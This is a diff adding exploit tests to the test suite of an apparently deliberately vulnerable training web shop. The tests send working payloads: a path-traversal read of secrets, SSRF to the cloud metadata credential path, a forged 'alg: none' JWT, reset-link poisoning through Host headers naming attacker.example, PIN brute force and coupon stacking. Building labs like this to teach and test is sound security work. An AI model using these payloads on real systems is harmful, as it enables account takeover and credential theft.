@@ -18,7 +18,7 @@ from urllib.parse import quote, urlencode
 from code_coach import weblab
 from code_coach.weblab.challenges import BY_ID, CHALLENGES, SKILLS
 from code_coach.weblab.flags import flag, proof_nonce
-from code_coach.weblab.site import read_session, serve
+from code_coach.weblab.site import make_token, read_session, read_token, serve
 
 SECRET = "test-secret-0123456789abcdef"
 FLAG = re.compile(r"FLAG\{[0-9a-f]{16}\}")
@@ -37,10 +37,11 @@ class Lab:
         return cls
 
 
-def request(method: str, path: str, *, body: dict | None = None, cookie: str = "") -> tuple[int, dict, str]:
+def request(method: str, path: str, *, body: dict | None = None, cookie: str = "",
+            extra: dict | None = None) -> tuple[int, dict, str]:
     lab = Lab.up()
     conn = http.client.HTTPConnection("127.0.0.1", lab.port, timeout=10)
-    headers = {}
+    headers = dict(extra or {})
     data = None
     if body is not None:
         data = urlencode(body)
@@ -223,6 +224,110 @@ class ExploitTests(unittest.TestCase):
         _, _, text = get("/download?file=" + quote("....//config/secrets.txt"))  # ...once
         self.assertEqual(flags_in(text), {expect("path-traversal")})
 
+    # ── the second set ──
+    def test_verbose_error(self):
+        status, headers, body = get("/api/books/3")
+        self.assertEqual(status, 200)
+        self.assertEqual(json.loads(body)["title"], "A Field Guide to Moths")
+        self.assertEqual(flags_in(body), set())
+        self.assertEqual(get("/api/books/99")[0], 404)
+        status, _, crash = get("/api/books/abc")
+        self.assertEqual(status, 500)
+        self.assertIn("Traceback", crash)
+        self.assertEqual(flags_in(crash), {expect("verbose-error")})
+
+    def test_mass_assignment(self):
+        request("POST", "/reset")
+        cookie = login()
+        _, _, before = get("/api/profile", cookie)
+        self.assertEqual(json.loads(before)["role"], "customer")
+        _, _, form = get("/account/profile", cookie)
+        self.assertNotIn('name="role"', form)  # the form never offers it
+        _, _, honest = request("POST", "/account/profile", body={"display_name": "G", "email": "g@example.com"},
+                               cookie=cookie)
+        self.assertEqual(flags_in(honest), set())
+        _, _, text = request("POST", "/account/profile", body={"display_name": "G", "role": "admin"}, cookie=cookie)
+        self.assertEqual(flags_in(text), {expect("mass-assignment")})
+        self.assertEqual(json.loads(get("/api/profile", cookie)[2])["role"], "admin")
+        request("POST", "/reset")
+
+    def test_pin_brute(self):
+        request("POST", "/reset")
+        found = set()
+        wrong = 0
+        for n in range(1000):
+            _, _, text = request("POST", "/staff/door", body={"pin": f"{n:03d}"})
+            if "Wrong code" in text:
+                wrong += 1
+                self.assertEqual(flags_in(text), set())
+            else:
+                found |= flags_in(text)
+                break
+        self.assertEqual(found, {expect("pin-brute")})
+
+    def test_coupon_stack(self):
+        _, _, once = request("POST", "/coupons", body={"book": 2, "code": "WELCOME10"})
+        self.assertIn("£22.05", once)  # 2450 less 10%
+        self.assertEqual(flags_in(once), set())
+        _, _, twice = request("POST", "/coupons", body={"book": 2, "code": "WELCOME10,WELCOME10"})
+        self.assertIn("already used", twice)
+        self.assertEqual(flags_in(twice), set())
+        _, _, text = request("POST", "/coupons", body={"book": 2, "code": "WELCOME10,welcome10,Welcome10"})
+        self.assertIn("30% off", text)
+        self.assertEqual(flags_in(text), {expect("coupon-stack")})
+
+    def preview(self, url: str) -> dict:
+        status, _, body = get("/api/preview?url=" + quote(url, safe=""))
+        self.assertEqual(status, 200)
+        return json.loads(body)
+
+    def test_ssrf(self):
+        self.assertEqual(self.preview("http://bramble.local/book/3")["preview"],
+                         "A Field Guide to Moths by H. Okonkwo - Bramble Books")
+        for blocked in ("http://localhost/", "http://127.0.0.1:8780/admin", "http://127.1/", "http://[::1]/"):
+            self.assertEqual(self.preview(blocked)["status"], 403, blocked)
+        self.assertEqual(self.preview("https://example.com/")["status"], 502)  # never the real internet
+        listing = self.preview("http://169.254.169.254/latest/meta-data/iam/security-credentials/")["preview"]
+        self.assertEqual(listing.strip(), "bramble-web")
+        got = self.preview("http://169.254.169.254/latest/meta-data/iam/security-credentials/bramble-web")
+        self.assertEqual(flags_in(got["preview"]), {expect("ssrf")})
+
+    def test_jwt_none(self):
+        cookie = login()
+        _, _, page_ = get("/account/api", cookie)
+        token = re.search(r"readonly>([^<]+)</textarea>", page_).group(1)
+        self.assertEqual(token, make_token(SECRET, "guest", "customer"))
+        _, _, me = request("GET", "/api/me", extra={"Authorization": "Bearer " + token})
+        self.assertEqual(json.loads(me), {"user": "guest", "role": "customer"})
+        # Editing the payload of a signed token is caught...
+        head, _, sig = token.split(".")
+
+        def b64(d):
+            return base64.urlsafe_b64encode(json.dumps(d).encode()).decode().rstrip("=")
+        forged = f"{head}.{b64({'sub': 'guest', 'role': 'admin'})}.{sig}"
+        self.assertEqual(request("GET", "/api/me", extra={"Authorization": "Bearer " + forged})[0], 401)
+        self.assertIsNone(read_token(SECRET, forged))
+        # ...but a token that says it is not signed is not checked at all.
+        unsigned = f"{b64({'alg': 'none', 'typ': 'JWT'})}.{b64({'sub': 'guest', 'role': 'admin'})}."
+        status, _, me = request("GET", "/api/me", extra={"Authorization": "Bearer " + unsigned})
+        self.assertEqual(status, 200)
+        self.assertEqual(flags_in(me), {expect("jwt-none")})
+
+    def test_reset_host(self):
+        _, _, honest = request("POST", "/forgot", body={"username": "admin"})
+        self.assertEqual(flags_in(honest), set())
+        self.assertNotIn("token=", honest)  # a normal request never shows the token
+        _, _, guest = request("POST", "/forgot", body={"username": "guest"}, extra={"Host": "attacker.example"})
+        self.assertIn("attacker.example", guest)
+        self.assertEqual(flags_in(guest), set())  # the admin is the target
+        _, _, text = request("POST", "/forgot", body={"username": "admin"}, extra={"Host": "attacker.example"})
+        self.assertEqual(flags_in(text), {expect("reset-host")})
+        token = re.search(r"token=([\w-]+)", text).group(1)
+        self.assertIn("for admin", get("/reset?token=" + token)[2])
+        _, _, fwd = request("POST", "/forgot", body={"username": "admin"},
+                            extra={"X-Forwarded-Host": "attacker.example"})
+        self.assertEqual(flags_in(fwd), {expect("reset-host")})
+
     def test_every_challenge_has_an_exploit_test(self):
         tested = {name[len("test_"):].replace("_", "-") for name in dir(self) if name.startswith("test_")}
         self.assertEqual({c.id for c in CHALLENGES} - tested, set())
@@ -230,8 +335,13 @@ class ExploitTests(unittest.TestCase):
     def test_no_flag_leaks_from_the_ordinary_pages(self):
         request("POST", "/reset")
         for path in ("/books", "/search", "/search?q=moth", "/checkout", "/download", "/login", "/book/1",
-                     "/account/orders?id=1042"):
-            _, _, text = get(path, login() if "account" in path else "")
+                     "/account/orders?id=1042", "/account", "/account/profile", "/api/profile", "/account/api",
+                     "/staff/door", "/staff-notes/", "/coupons", "/forgot", "/api/books/1",
+                     "/api/preview?url=http://bramble.local/book/1"):
+            _, _, text = get(path, login() if "account" in path or "profile" in path else "")
+            if path == "/staff-notes/":
+                self.assertEqual(flags_in(text), {expect("robots")})
+                continue
             self.assertEqual(flags_in(text), set(), path)
 
 
